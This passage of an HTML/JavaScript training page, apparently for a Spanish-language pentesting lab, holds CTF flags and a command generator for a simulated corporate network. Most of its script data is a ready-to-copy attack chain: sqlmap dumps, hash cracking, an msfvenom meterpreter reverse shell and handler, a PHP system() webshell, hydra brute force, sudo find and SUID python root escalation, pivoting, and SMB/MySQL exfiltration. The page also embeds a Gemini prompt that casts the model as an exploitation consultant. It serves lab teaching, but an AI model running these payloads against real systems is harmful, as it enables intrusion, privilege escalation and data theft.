+                    <p class="code-font text-[10px] text-yellow-400 break-all">FLAG{F3_FTP_P1V0T_CR3D_CFT2026}</p>
+                    <p class="text-[10px] text-slate-500 mt-1.5">Credenciales por defecto (msfadmin/msfadmin) → <code class="text-slate-400">FLAG.txt</code>.</p>
+                </div>
+
+                <div class="bg-slate-950 border border-slate-800 rounded-lg p-3">
+                    <div class="flex items-center justify-between mb-1.5">
+                        <span class="text-[9px] font-bold text-cyan-400 uppercase tracking-wider">Fase 5.2 · SSH (Login)</span>
+                        <i data-lucide="flag" class="w-3 h-3 text-yellow-400"></i>
+                    </div>
+                    <p class="code-font text-[10px] text-yellow-400 break-all">FLAG{F4_SSH_ADM1N_BRUT3_CFT2026}</p>
+                    <p class="text-[10px] text-slate-500 mt-1.5">Login por fuerza bruta (admin/admin123) → <code class="text-slate-400">/home/admin/flag.txt</code>.</p>
+                </div>
+
+                <div class="bg-slate-950 border border-slate-800 rounded-lg p-3">
+                    <div class="flex items-center justify-between mb-1.5">
+                        <span class="text-[9px] font-bold text-cyan-400 uppercase tracking-wider">Fase 5.3 · SSH (PrivEsc)</span>
+                        <i data-lucide="flag" class="w-3 h-3 text-yellow-400"></i>
+                    </div>
+                    <p class="code-font text-[10px] text-yellow-400 break-all">FLAG{F4_SSH_R00T_PR1V_CFT2026}</p>
+                    <p class="text-[10px] text-slate-500 mt-1.5">Escalación con sudo NOPASSWD en find → <code class="text-slate-400">/root/flag.txt</code>.</p>
+                </div>
+
+                <div class="bg-slate-950 border border-slate-800 rounded-lg p-3">
+                    <div class="flex items-center justify-between mb-1.5">
+                        <span class="text-[9px] font-bold text-cyan-400 uppercase tracking-wider">Fase 5.4 · SMB (Público)</span>
+                        <i data-lucide="flag" class="w-3 h-3 text-yellow-400"></i>
+                    </div>
+                    <p class="code-font text-[10px] text-yellow-400 break-all">FLAG{F5_SMB_PUB_AN0N1M0_CFT2026}</p>
+                    <p class="text-[10px] text-slate-500 mt-1.5">Share <code class="text-slate-400">compartido</code> accesible de forma anónima.</p>
+                </div>
+
+                <div class="bg-slate-950 border border-slate-800 rounded-lg p-3">
+                    <div class="flex items-center justify-between mb-1.5">
+                        <span class="text-[9px] font-bold text-cyan-400 uppercase tracking-wider">Fase 5.4 · SMB (Confidencial)</span>
+                        <i data-lucide="flag" class="w-3 h-3 text-yellow-400"></i>
+                    </div>
+                    <p class="code-font text-[10px] text-yellow-400 break-all">FLAG{F5_SMB_C0NF1D_CR3D_CFT2026}</p>
+                    <p class="text-[10px] text-slate-500 mt-1.5">Share <code class="text-slate-400">confidencial</code> (empleado/empleado123).</p>
+                </div>
+
+                <div class="bg-slate-950 border border-slate-800 rounded-lg p-3">
+                    <div class="flex items-center justify-between mb-1.5">
+                        <span class="text-[9px] font-bold text-cyan-400 uppercase tracking-wider">Fase 5.5 · MySQL DB</span>
+                        <i data-lucide="flag" class="w-3 h-3 text-yellow-400"></i>
+                    </div>
+                    <p class="code-font text-[10px] text-yellow-400 break-all">FLAG{F5_MYSQL_D4T4_3XF1L7R4T10N_CFT2026}</p>
+                    <p class="text-[10px] text-slate-500 mt-1.5">Tabla <code class="text-slate-400">_flag_ctf</code> en la base <code class="text-slate-400">cft_valparaiso</code>.</p>
+                </div>
+
+            </div>
+        </div>
+    </section>
+
+    <!-- FOOTER -->
+    <footer class="border-t border-slate-800/80 bg-slate-950/80 backdrop-blur py-5 text-center text-xs text-slate-500 px-6">
+        <p>© 2026 CFT Valparaíso - Laboratorio de Pentesting & Auditoría de Redes Corporativas.</p>
+        <p class="text-[10px] text-slate-600 mt-1">Este entorno simulado cumple una función 100% educativa. El uso de las herramientas de Metasploit debe ser ejecutado en redes controladas y autorizadas.</p>
+    </footer>
+
+    <!-- LOGIC SCRIPT -->
+    <script>
+        lucide.createIcons();
+
+        // DATOS DE HOSTS DEL LAB PARA EL GENERADOR INTERACTIVO
+        const hostsInfo = {
+            web: {
+                id: 'web',
+                name: "empresa-web-publica",
+                ip: "10.50.10.10",
+                description: "Servidor Web con puerto 80 expuesto mediante Apache y ejecutando DVWA (Damn Vulnerable Web Application). Es el único punto visible de la DMZ y contiene dos tarjetas (dual-homed), permitiendo la fase de Pivoting para ingresar de la DMZ a la Red Corporativa.",
+                vulnerability: "DVWA File Upload (Low Security) que permite RCE al subir código PHP no validado, o inyección SQL (SQLi) automatizable con sqlmap.",
+                flags: [
+                    { code: "FLAG{F1_ENUM_G0BUST3R_CFT2026}", note: "Gobuster descubre /flag_enum.txt sin autenticación" },
+                    { code: "FLAG{F2_RCE_W3BSHELL_CFT2026}",  note: "RCE vía webshell → /flag_rce.txt (fuera del webroot)" }
+                ],
+                payloads: [
+                    {
+                        name: "Reconocimiento - Nmap + Gobuster (Fase 1)",
+                        ref: "recon_enum",
+                        commandType: "manual_shell",
+                        details: "Primer paso de la auditoría: nmap identifica Apache 2.4.38 + DVWA. Gobuster con extensión .txt descubre 'flag_enum.txt' expuesto en la raíz del sitio sin autenticación — el primer flag del laboratorio.",
+                        venom: "nmap -sV -sC -T4 10.50.10.10\ngobuster dir -u http://10.50.10.10 -w /usr/share/wordlists/dirb/common.txt -x php,txt -t 30",
+                        console: "# /flag_enum.txt (Status 200) descubierto por gobuster:\ncurl http://10.50.10.10/flag_enum.txt"
+                    },
+                    {
+                        name: "SQL Injection - SQLMap Dump (Fase 2)",
+                        ref: "sqli_sqlmap",
+                        commandType: "manual_shell",
+                        details: "DVWA → SQL Injection (Security: Low) es vulnerable en el parámetro 'id'. SQLMap automatiza el volcado de la tabla 'users' de la base 'dvwa', revelando hashes MD5 de admin y gordonb crackeables con John + rockyou.",
+                        venom: "sqlmap -u \"http://10.50.10.10/vulnerabilities/sqli/?id=1&Submit=Submit\" --cookie=\"PHPSESSID=TU_COOKIE_AQUI; security=low\" -D dvwa -T users --dump --batch",
+                        console: "# Crackear el hash de 'admin' (5f4dcc3b...):\necho \"5f4dcc3b5aa765d61d8327deb882cf99\" > hash.txt\njohn hash.txt --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt\n# john --show hash.txt -> password"
+                    },
+                    {
+                        name: "PHP Meterpreter Reverse TCP (Staged)",
+                        ref: "php/meterpreter/reverse_tcp",
+                        commandType: "msfvenom_upload",
+                        details: "Óptimo para la explotación del módulo File Upload en la interfaz web de DVWA. El código generado se guarda directamente como un script .php de subida.",
+                        venom: "msfvenom -p php/meterpreter/reverse_tcp LHOST={LHOST} LPORT={LPORT} -f raw -o shell.php",
+                        console: "use exploit/multi/handler\nset payload php/meterpreter/reverse_tcp\nset LHOST {LHOST}\nset LPORT {LPORT}\nset ExitOnSession false\nexploit -j"
+                    },
+                    {
+                        name: "PHP Simple Cmd Shell (Manual)",
+                        ref: "php_simple_shell",
+                        commandType: "manual_shell",
+                        details: "Formato minimalista ideal para verificar rápidamente la existencia de inyección/ejecución remota de comandos sin alertar firewalls ni desplegar Meterpreter.",
+                        venom: "echo '<?php system($_GET[\"cmd\"]); ?>' > cmd.php",
+                        console: "# Ejecuta en tu navegador o curl:\ncurl 'http://10.50.10.10/hackable/uploads/cmd.php?cmd=cat+/flag_rce.txt'"
+                    },
+                    {
+                        name: "Linux ELF Meterpreter Native (Stageless)",
+                        ref: "linux/x86/meterpreter_reverse_tcp",
+                        commandType: "msfvenom_linux_upgrade",
+                        details: "Binario nativo compilado ELF (x86) excelente para actualizar un shell PHP inicial a una sesión de Meterpreter sólida de bajo nivel.",
+                        venom: "msfvenom -p linux/x86/meterpreter_reverse_tcp LHOST={LHOST} LPORT={LPORT_UPGRADE} -f elf -o /tmp/meterpreter_linux",
+                        console: "# Escucha en msfconsole para la actualización:\nuse exploit/multi/handler\nset payload linux/x86/meterpreter_reverse_tcp\nset LHOST {LHOST}\nset LPORT {LPORT_UPGRADE}\nexploit -j\n\n# En Meterpreter PHP inicial (Sesión 1):\nupload /tmp/meterpreter_linux /tmp/meterpreter_linux\nshell\nchmod +x /tmp/meterpreter_linux\n/tmp/meterpreter_linux &"
+                    }
+                ]
+            },
+            ftp: {
+                id: 'ftp',
+                name: "empresa-ftp-legado",
+                ip: "10.50.20.30",
+                description: "Servidor FTP heredado que ejecuta vsftpd. Solo es alcanzable después de establecer el Pivote en el Servidor Web (DVWA) y configurar un enrutamiento o un proxy SOCKS5.",
+                vulnerability: "Uso de credenciales de administración por defecto expuestas (msfadmin:msfadmin) y transmisión en texto plano de protocolos de red.",
+                flags: [
+                    { code: "FLAG{F3_FTP_P1V0T_CR3D_CFT2026}", note: "FLAG.txt en el home de msfadmin" }
+                ],
+                payloads: [
+                    {
+                        name: "FTP Login Brute-Force (Auxiliary)",
+                        ref: "auxiliary/scanner/ftp/ftp_login",
+                        commandType: "auxiliary",
+                        details: "Módulo auxiliar para validar automáticamente un set de credenciales a través del túnel proxychains.",
+                        venom: "proxychains hydra -l msfadmin -P /usr/share/wordlists/rockyou.txt ftp://10.50.20.30 -t 4",
+                        console: "use auxiliary/scanner/ftp/ftp_login\nset RHOSTS 10.50.20.30\nset USERPASS_FILE /usr/share/metasploit-framework/data/wordlists/common_users_passwords.txt\nrun"
+                    },
+                    {
+                        name: "FTP File Retrieval (Proxychains)",
+                        ref: "ftp_manual",
+                        commandType: "manual_shell",
+                        details: "Descarga manual de archivos críticos del laboratorio una vez validadas las credenciales por defecto.",
+                        venom: "proxychains ftp 10.50.20.30\n# User: msfadmin\n# Pass: msfadmin",
+                        console: "ftp> ls -la\nftp> get FLAG.txt\nftp> exit"
+                    }
+                ]
+            },
+            ssh: {
+                id: 'ssh',
+                name: "empresa-ssh-admin",
+                ip: "10.50.20.40",
+                description: "Servidor SSH interno de administración con sistema operativo Ubuntu. Inaccesible de manera externa sin configurar el Pivote SOCKS5.",
+                vulnerability: "Credenciales de SSH débiles (empleado:empleado2024, admin:admin123, root:toor) y mala configuración de permisos SUDO (NOPASSWD para find), así como un SUID alternativo en Python.",
+                flags: [
+                    { code: "FLAG{F4_SSH_ADM1N_BRUT3_CFT2026}", note: "/home/admin/flag.txt tras login por fuerza bruta" },
+                    { code: "FLAG{F4_SSH_R00T_PR1V_CFT2026}",   note: "/root/flag.txt tras escalar privilegios" }
+                ],
+                payloads: [
+                    {
+                        name: "SSH Auxiliary Login Scanner",
+                        ref: "auxiliary/scanner/ssh/ssh_login",
+                        commandType: "auxiliary",
+                        details: "Prueba rápida y automatizada de credenciales sobre SSH en la red interna a través del Pivote configurado.",
+                        venom: "proxychains hydra -L usuarios.txt -P passwords.txt ssh://10.50.20.40 -t 4",
+                        console: "use auxiliary/scanner/ssh/ssh_login\nset RHOSTS 10.50.20.40\nset USERNAME admin\nset PASSWORD admin123\nrun"
+                    },
+                    {
+                        name: "Sudo Find Privilege Escalation (PrivEsc)",
+                        ref: "privesc_find",
+                        commandType: "manual_shell",
+                        details: "Una vez dentro como 'empleado', la vulnerabilidad de permisos SUDO permite ejecutar find con escape a shell interactivo con permisos completos de root.",
+                        venom: "proxychains ssh empleado@10.50.20.40\n# Ingresar password: empleado2024",
+                        console: "$ sudo -l\n# Se confirma (root) NOPASSWD: /usr/bin/find\n\n$ sudo find . -exec /bin/sh \\; -quit\n# Ejecutar 'id' para confirmar uid=0(root)"
+                    },
+                    {
+                        name: "SUID Python3 Privilege Escalation (Vector Alternativo)",
+                        ref: "privesc_suid_python",
+                        commandType: "manual_shell",
+                        details: "Vector alternativo de escalación (GTFOBins): el binario python3 tiene el bit SUID activo. Cualquier usuario puede invocarlo para spawnear una shell con UID 0, sin depender de la regla sudo sobre find.",
+                        venom: "find / -perm -4000 -type f 2>/dev/null\n# /usr/bin/python3.10  <-- SUID activo",
+                        console: "python3 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'\n# id -> uid=0(root) gid=0(root) groups=0(root)"
+                    }
+                ]
+            },
+            smb: {
+                id: 'smb',
+                name: "empresa-smb-archivos",
+                ip: "10.50.20.50",
+                description: "Servidor de archivos Samba configurado para la red interna. Comparte recursos públicos y privados de finanzas.",
+                vulnerability: "Directorios compartidos públicos legibles sin autenticación ('compartido') que contienen IPs de la red, y compartidos sensibles protegidos por contraseñas vulnerables ('confidencial').",
+                flags: [
+                    { code: "FLAG{F5_SMB_PUB_AN0N1M0_CFT2026}", note: "Share 'compartido' accesible de forma anónima" },
+                    { code: "FLAG{F5_SMB_C0NF1D_CR3D_CFT2026}", note: "Share 'confidencial' con empleado/empleado123" }
+                ],
+                payloads: [
+                    {
+                        name: "SMB Enumeration (Auxiliary)",
+                        ref: "auxiliary/scanner/smb/smb_enumshares",
+                        commandType: "auxiliary",
+                        details: "Mapeo completo de recursos compartidos activos y políticas de acceso sobre el host de archivos.",
+                        venom: "proxychains smbclient -L //10.50.20.50 -N",
+                        console: "use auxiliary/scanner/smb/smb_enumshares\nset RHOSTS 10.50.20.50\nrun"
+                    },
+                    {
+                        name: "Exfiltración con smbclient",
+                        ref: "smbclient_manual",
+                        commandType: "manual_shell",
+                        details: "Conexión directa para exfiltrar archivos de auditoría y capturar los flags del laboratorio.",
+                        venom: "# Conexión Anónima (compartido):\nproxychains smbclient //10.50.20.50/compartido -N\n\n# Conexión Privada (confidencial):\nproxychains smbclient //10.50.20.50/confidencial -U empleado%empleado123",
+                        console: "smb: \\> ls\nsmb: \\> get FLAG.txt\nsmb: \\> get accesos_sistemas.txt"
+                    }
+                ]
+            },
+            db: {
+                id: 'db',
+                name: "empresa-db-interna",
+                ip: "10.50.20.20",
+                description: "Servidor de Base de Datos MySQL 5.7 interna. Contiene tablas con salarios, nombres de personal, hashes de accesos corporativos y el Flag de fin de auditoría.",
+                vulnerability: "Acceso con contraseña administrativa de root filtrada en el historial bash del SSH de administración y en los archivos del SMB confidencial.",
+                flags: [
+                    { code: "FLAG{F5_MYSQL_D4T4_3XF1L7R4T10N_CFT2026}", note: "Tabla _flag_ctf en la base cft_valparaiso" }
+                ],
+                payloads: [
+                    {
+                        name: "MySQL Command Audit (Manual)",
+                        ref: "mysql_exfil",
+                        commandType: "manual_shell",
+                        details: "Uso del cliente nativo de base de datos de Kali a través del proxy SOCKS5 para exfiltrar las tablas del CFT de forma manual.",
+                        venom: "proxychains mariadb -h 10.50.20.20 -u root -proot_compromised_pass",
+                        console: "USE cft_valparaiso;\nSHOW TABLES;\nSELECT * FROM usuarios_sistema;\nSELECT * FROM _flag_ctf;"
+                    },
+                    {
+                        name: "MySQL Port Forwarding (Meterpreter Direct)",
+                        ref: "portfwd_db",
+                        commandType: "auxiliary",
+                        details: "Usa Meterpreter para redirigir el puerto 3306 de la base de datos interna a un puerto local en tu host de auditoría, evitando fallos de Proxychains.",
+                        venom: "# Ejecuta desde tu sesión Meterpreter activa:\nmeterpreter > portfwd add -l 13306 -p 3306 -r 10.50.20.20",
+                        console: "# En un terminal nuevo de Kali (sin proxychains):\nmariadb -h 127.0.0.1 -P 13306 -u root -proot_compromised_pass"
+                    },
+                    {
+                        name: "MySQL Login + SQL Query (Módulos Nativos MSF)",
+                        ref: "auxiliary/admin/mysql/mysql_sql",
+                        commandType: "auxiliary",
+                        details: "Valida las credenciales filtradas (root/root_compromised_pass) con mysql_login y ejecuta SQL directamente desde msfconsole con mysql_sql — alternativa nativa cuando un cliente externo vía proxychains falla.",
+                        venom: "proxychains nmap -sV -Pn -p3306 10.50.20.20",
+                        console: "use auxiliary/scanner/mysql/mysql_login\nset RHOSTS 10.50.20.20\nset USERNAME root\nset PASSWORD root_compromised_pass\nrun\n\nuse auxiliary/admin/mysql/mysql_sql\nset RHOSTS 10.50.20.20\nset USERNAME root\nset PASSWORD root_compromised_pass\nset SQL \"SELECT * FROM cft_valparaiso._flag_ctf\"\nrun"
+                    }
+                ]
+            }
+        };
+
+        let currentTarget = "web";
+        let currentPayloadIndex = 0;
+
+        // INICIALIZACIÓN DE LA VISTA AL CARGAR EL SISTEMA
+        function initApp() {
+            // Cargar API key de local storage si existe
+            const savedKey = localStorage.getItem("gemini_api_key");
+            if (savedKey) {
+                document.getElementById("api-key-input").value = savedKey;
+            }
+            selectTarget("web");
+        }
+
+        // CONTROL DE TABS EN MANUAL
+        function switchTab(tabId) {
+            // Deseleccionar todas las pestañas
+            ['staged', 'pivoting', 'cheatsheet'].forEach(id => {
+                const btn = document.getElementById(`tab-btn-${id}`);
+                const content = document.getElementById(`tab-${id}`);
+                btn.className = "flex-1 py-2.5 text-xs font-semibold rounded-lg text-slate-400 hover:text-slate-200 hover:bg-slate-900 transition-all flex items-center justify-center gap-2";
+                content.classList.add("hidden");
+            });
+
+            // Seleccionar la actual
+            const activeBtn = document.getElementById(`tab-btn-${tabId}`);
+            const activeContent = document.getElementById(`tab-${tabId}`);
+            activeBtn.className = "flex-1 py-2.5 text-xs font-semibold rounded-lg text-emerald-400 border border-emerald-500/20 bg-emerald-950/20 transition-all flex items-center justify-center gap-2";
+            activeContent.classList.remove("hidden");
+        }
+
+        // SELECCIÓN DE UN CONTENEDOR DESDE EL MAPA O EL SELECT
+        function selectTarget(hostId) {
+            if(hostId === 'kali') {
+                document.getElementById("exploit-explanation-box").innerHTML = `
+                    <div class="space-y-1.5">
+                        <p class="font-bold text-slate-300">kali-auditor (10.50.10.99)</p>
+                        <p>Tu máquina de ataque, ubicada en la red DMZ (10.50.10.0/24). Solo tiene visibilidad directa sobre <span class="text-cyan-400">empresa-web-publica</span>; para alcanzar la Red Corporativa (10.50.20.0/24) primero debes pivotar a través de ese host.</p>
+                        <p class="mt-1 font-bold text-slate-300">Herramientas disponibles:</p>
+                        <p class="text-emerald-400 code-font text-[10px]">nmap · gobuster · sqlmap · john · hydra · msfconsole · proxychains · smbclient</p>
+                        <p class="mt-1 text-slate-500 text-[10px]">Selecciona un host de la DMZ o de la Red Interna en el mapa para configurar su payload de explotación.</p>
+                    </div>
+                `;
+                document.getElementById("terminal-commands-box").textContent =
+`# Verificación inicial de conectividad desde kali-auditor:
+ip addr show eth0 | grep inet
+ping -c 3 10.50.10.10        # único host visible en la DMZ
+ping -c 2 10.50.20.20         # debe FALLAR (red corporativa aun no enrutada)
+
+# Una vez tengas Meterpreter + autoroute + socks_proxy activos:
+proxychains nmap -sT -Pn -T3 10.50.20.0/24`;
+                return;
+            }
+            currentTarget = hostId;
+            document.getElementById("target-host-select").value = hostId;
+
+            // Actualizar bordes en el mapa de red interactivo
+            ['web','ftp','ssh','smb','db'].forEach(id => {
+                const el = document.getElementById(`node-${id}`);
+                if (el) {
+                    if (id === hostId) {
+                        el.classList.add("border-cyan-400", "neon-glow-cyan");
+                        el.classList.remove("border-slate-800");
+                    } else {
+                        el.classList.remove("border-cyan-400", "neon-glow-cyan");
+                        el.classList.add("border-slate-800");
+                    }
+                }
+            });
+
+            currentPayloadIndex = 0;
+            renderPayloadTypes();
+            generateCommands();
+        }
+
+        function onTargetSelectChange() {
+            const hostId = document.getElementById("target-host-select").value;
+            selectTarget(hostId);
+        }
+
+        // RENDER DE OPCIONES DE PAYLOADS
+        function renderPayloadTypes() {
+            const container = document.getElementById("payload-type-container");
+            container.innerHTML = "";
+            const hostData = hostsInfo[currentTarget];
+
+            hostData.payloads.forEach((payload, index) => {
+                const isActive = index === currentPayloadIndex;
+                const btnClass = isActive 
+                    ? "text-left p-2.5 bg-cyan-950/40 text-cyan-400 border border-cyan-500/80 rounded-lg text-xs font-semibold transition-all shadow"
+                    : "text-left p-2.5 bg-slate-950 hover:bg-slate-900 text-slate-400 border border-slate-800 hover:border-slate-700 rounded-lg text-xs transition-all";
+                
+                const btn = document.createElement("button");
+                btn.className = btnClass;
+                btn.onclick = () => {
+                    currentPayloadIndex = index;
+                    renderPayloadTypes();
+                    generateCommands();
+                };
+                btn.innerHTML = `
+                    <span class="block text-[11px] font-bold text-white truncate">${payload.name}</span>
+                    <span class="block text-[9px] code-font text-slate-500 mt-0.5 truncate">${payload.ref}</span>
+                `;
+                container.appendChild(btn);
+            });
+        }
+
+        // GENERACIÓN DE COMANDOS COMPILADOS DE MSFVENOM Y CONSOLE
+        function generateCommands() {
+            const hostData = hostsInfo[currentTarget];
+            const payload = hostData.payloads[currentPayloadIndex];
+            const lhost = document.getElementById("lhost-input").value || "10.50.10.99";
+            const lport = document.getElementById("lport-input").value || "4444";
+            const lportUpgrade = parseInt(lport) + 1111; // Puerto alternativo seguro para upgrade
+
+            let commandOutput = "";
+            
+            // Reemplazo de variables
+            let venomCmd = payload.venom
+                .replace(/{LHOST}/g, lhost)
+                .replace(/{LPORT}/g, lport)
+                .replace(/{LPORT_UPGRADE}/g, lportUpgrade);
+
+            let consoleCmd = payload.console
+                .replace(/{LHOST}/g, lhost)
+                .replace(/{LPORT}/g, lport)
+                .replace(/{LPORT_UPGRADE}/g, lportUpgrade);
+
+            if (payload.commandType === "msfvenom_upload") {
+                commandOutput = `# 1. Generar la carga útil con MSFVenom en tu Kali:\n${venomCmd}\n\n# 2. Iniciar el escuchador (Handler) en Metasploit:\nmsfconsole -q -x "${consoleCmd.replace(/\n/g, '; ')}"`;
+            } else if (payload.commandType === "msfvenom_linux_upgrade") {
+                commandOutput = `# 1. Generar payload de actualización ELF Linux en Kali:\n${venomCmd}\n\n# 2. Preparar el escuchador en Metasploit:\n${consoleCmd.split("\n\n")[0]}\n\n# 3. Comandos de carga y ejecución en tu sesión Meterpreter PHP inicial:\n${consoleCmd.split("\n\n")[1]}`;
+            } else if (payload.commandType === "manual_shell") {
+                commandOutput = `# Comando directo de explotación/acceso:\n${venomCmd}\n\n# Comandos adicionales:\n${consoleCmd}`;
+            } else if (payload.commandType === "auxiliary") {
+                commandOutput = `# 1. Escaneo mediante Proxychains (Herramienta externa):\n${venomCmd}\n\n# 2. O mediante módulo nativo en Metasploit (Requiere sesión de pivote previa):\nmsfconsole -q -x "${consoleCmd.replace(/\n/g, '; ')}"`;
+            }
+
+            document.getElementById("terminal-commands-box").textContent = commandOutput;
+            
+            // Actualizar explicaciones contextuales
+            const flagsHtml = hostData.flags.map(f => `
+                <li class="code-font text-[10px] text-yellow-400 break-all">
+                    🚩 ${f.code} <span class="text-slate-500 font-sans">— ${f.note}</span>
+                </li>`).join('');
+
+            document.getElementById("exploit-explanation-box").innerHTML = `
+                <div class="space-y-1.5">
+                    <p class="font-bold text-slate-300">Descripción del Host:</p>
+                    <p>${hostData.description}</p>
+                    <p class="mt-1 font-bold text-slate-300">Vulnerabilidad de Entrada:</p>
+                    <p class="text-amber-400">${hostData.vulnerability}</p>
+                    <p class="mt-1 font-bold text-slate-300">Detalles Técnicos del Payload Seleccionado:</p>
+                    <p class="text-cyan-400">${payload.details}</p>
+                    <p class="mt-1 font-bold text-slate-300">Flags obtenibles en este host:</p>
+                    <ul class="space-y-1">${flagsHtml}</ul>
+                </div>
+            `;
+        }
+
+        // COPIAR AL PORTAPAPELES (SOPORTE PARA IFRAME)
+        function copyGeneratedCommand() {
+            const box = document.getElementById("terminal-commands-box");
+            const range = document.createRange();
+            range.selectNode(box);
+            window.getSelection().removeAllRanges();
+            window.getSelection().addRange(range);
+            
+            try {
+                const successful = document.execCommand('copy');
+                if(successful) {
+                    alert("¡Comandos copiados al portapapeles con éxito!");
+                } else {
+                    alert("No se pudo copiar de forma automática. Por favor, selecciona el texto de forma manual.");
+                }
+            } catch (err) {
+                alert("Error al intentar copiar al portapapeles.");
+            }
+            window.getSelection().removeAllRanges();
+        }
+
+        // VALIDACIÓN DE TRIVIA / AUTOEVALUACIÓN
+        function checkAnswer(button, questionNum, optionIdx) {
+            const p = button.parentElement;
+            const buttons = p.getElementsByTagName("button");
+            
+            // Deshabilitar todos para evitar multihit
+            for(let i=0; i<buttons.length; i++) {
+                buttons[i].disabled = true;
+                buttons[i].className = buttons[i].className.replace("border-slate-800", "border-slate-900").replace("text-slate-400", "text-slate-600");
+            }
+
+            const feedback = document.getElementById("quiz-feedback");
+
+            if (questionNum === 1) {
+                if (optionIdx === 0) {
+                    button.className = "text-left bg-emerald-950/40 border-2 border-emerald-500 rounded-lg p-2.5 text-xs text-emerald-400 font-semibold";
+                    feedback.innerHTML = "<span class='text-emerald-400 font-bold'>¡Correcto!</span> Dado que SOCKS encapsula y transporta solo datos de transporte TCP/UDP, no puede encaminar paquetes ICMP de ping. Por lo tanto, sin el flag '-Pn', Nmap asume incorrectamente que el host está inactivo y detiene el escaneo.";
+                } else {
+                    button.className = "text-left bg-red-950/40 border-2 border-red-500 rounded-lg p-2.5 text-xs text-red-400 font-semibold";
+                    feedback.innerHTML = "<span class='text-red-400 font-bold'>Incorrecto.</span> El modificador '-Pn' es vital porque el ping de red (ICMP) falla de forma categórica a través de un proxy SOCKS.";
+                }
+            } else if (questionNum === 2) {
+                if (optionIdx === 1) {
+                    button.className = "text-left bg-emerald-950/40 border-2 border-emerald-500 rounded-lg p-2.5 text-xs text-emerald-400 font-semibold";
+                    feedback.innerHTML = "<span class='text-emerald-400 font-bold'>¡Correcto!</span> El puerto por defecto establecido por Metasploit para SOCKS5 es el 1080. Al configurar proxychains4 para mapear localmente a 127.0.0.1 en dicho puerto, el tráfico de tus utilidades externas se tuneliza de manera automática.";
+                } else {
+                    button.className = "text-left bg-red-950/40 border-2 border-red-500 rounded-lg p-2.5 text-xs text-red-400 font-semibold";
+                    feedback.innerHTML = "<span class='text-red-400 font-bold'>Incorrecto.</span> El módulo 'socks_proxy' crea por convención un puerto local 1080 en formato SOCKS5 en localhost para enrutar el tráfico de proxychains.";
+                }
+            }
+        }
+
+        // GUARDADO DE CLAVE API
+        function saveApiKey() {
+            const key = document.getElementById("api-key-input").value.trim();
+            if (key) {
+                localStorage.setItem("gemini_api_key", key);
+                alert("¡API Key guardada de forma segura en almacenamiento local!");
+            } else {
+                localStorage.removeItem("gemini_api_key");
+                alert("API Key eliminada.");
+            }
+        }
+
+        // INTEGRACIÓN DE CONSULTA INTELIGENTE CON GEMINI
+        async function askGemini() {
+            const apiKey = document.getElementById("api-key-input").value.trim();
+            const query = document.getElementById("user-query").value.trim();
+            const chatBox = document.getElementById("chat-box");
+
+            if (!apiKey) {
+                alert("Por favor, ingresa primero tu clave de API de Gemini.");
+                return;
+            }
+            if (!query) {
+                return;
+            }
+
+            // Mostrar la pregunta del usuario en pantalla
+            const userMsg = document.createElement("div");
+            userMsg.className = "bg-slate-900 border-l-2 border-cyan-400 p-2.5 rounded text-xs mt-2";
+            userMsg.innerHTML = `<span class="font-bold text-cyan-400 block mb-0.5">Tú:</span> ${query}`;
+            chatBox.appendChild(userMsg);
+            document.getElementById("user-query").value = "";
+            chatBox.scrollTop = chatBox.scrollHeight;
+
+            // Loader animado
+            const loader = document.createElement("div");
+            loader.className = "text-slate-500 italic mt-2 animate-pulse";
+            loader.id = "gemini-loader";
+            loader.textContent = "Gemini está analizando la red y generando la respuesta técnica...";
+            chatBox.appendChild(loader);
+            chatBox.scrollTop = chatBox.scrollHeight;
+
+            // Inyectamos el contexto de todo el laboratorio simulado
+            const context = `
+            Actúa como un experto consultor de seguridad informática y auditor de Metasploit. El usuario está trabajando en un laboratorio simulado de Pentesting y Auditoría en la academia CFT Valparaíso 2026.
+            
+            Estructura de la Infraestructura Simulada:
+            - Red DMZ (10.50.10.0/24):
+              * Host Auditor Kali (10.50.10.99)
+              * Servidor Web empresa-web-publica (10.50.10.10 / 10.50.20.10). Posee DVWA (Apache+PHP). Tiene un vector de File Upload en nivel Low, permitiendo subir un reverse shell PHP, y también inyección SQL (vulnerable a sqlmap). Tiene dos interfaces de red, actuando como el PUNTO DE PIVOTE.
+            - Red Corporativa Interna (10.50.20.0/24) - Inalcanzable directamente desde Kali, requiere Pivoting:
+              * Base de datos empresa-db-interna (10.50.20.20) en MySQL 5.7. Contraseña expuesta en bash history y smb: root_compromised_pass. Base de datos: cft_valparaiso.
+              * Servidor FTP empresa-ftp-legado (10.50.20.30) corriendo vsftpd con credenciales por defecto msfadmin / msfadmin.
+              * Servidor SSH empresa-ssh-admin (10.50.20.40) corriendo OpenSSH. Credenciales débiles (admin:admin123, empleado:empleado2024, root:toor). Vector de escalación de privilegios local a través de permisos SUDO NOPASSWD en /usr/bin/find o SUID alternativo en Python. El script 'conectar_db.sh' y '.bash_history' del administrador revelan credenciales a otros servicios.
+              * Servidor SMB empresa-smb-archivos (10.50.20.50) con recursos compartidos Samba. Recurso 'compartido' accesible de forma anónima sin autenticar (contiene organigramas, IPs del laboratorio y políticas). Recurso 'confidencial' que requiere credenciales (empleado:empleado123) y exfiltra archivos de nóminas y contraseñas de bases de datos.
+            
+            Estrategia de Explotación y Pivoting:
+            1. En DVWA se sube shell.php y se recibe sesión Meterpreter PHP.
+            2. Se genera payload binario nativo Linux ELF con msfvenom y se sube usando la sesión inicial (para mayor estabilidad).
+            3. Se añade la ruta a la red corporativa usando: 'run post/multi/manage/autoroute SUBNET=10.50.20.0'.
+            4. Se levanta un proxy SOCKS5 en Metasploit en localhost:1080.
+            5. Se configuran las herramientas del sistema de Kali editando '/etc/proxychains4.conf' añadiendo 'socks5 127.0.0.1 1080'.
+            6. Se escanea la red interna con 'proxychains nmap -sT -Pn 10.50.20.0/24'.
+            
+            Por favor, responde a la consulta del alumno de manera directa, breve, técnica y educativa, enfocándote en comandos específicos de Metasploit o linux aplicados al laboratorio CFT Valparaíso 2026.
+            `;
+
+            // Ejecutamos llamada con exponencial backoff para estabilidad
+            let retries = 5;
+            let delay = 1000;
+            let success = false;
+            let responseText = "";
+
+            while(retries > 0 && !success) {
+                try {
+                    const response = await fetch(`https://generativelanguage.googleapis.com/v1beta/models/gemini-2.5-flash-preview-09-2025:generateContent?key=${apiKey}`, {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json'
+                        },
+                        body: JSON.stringify({
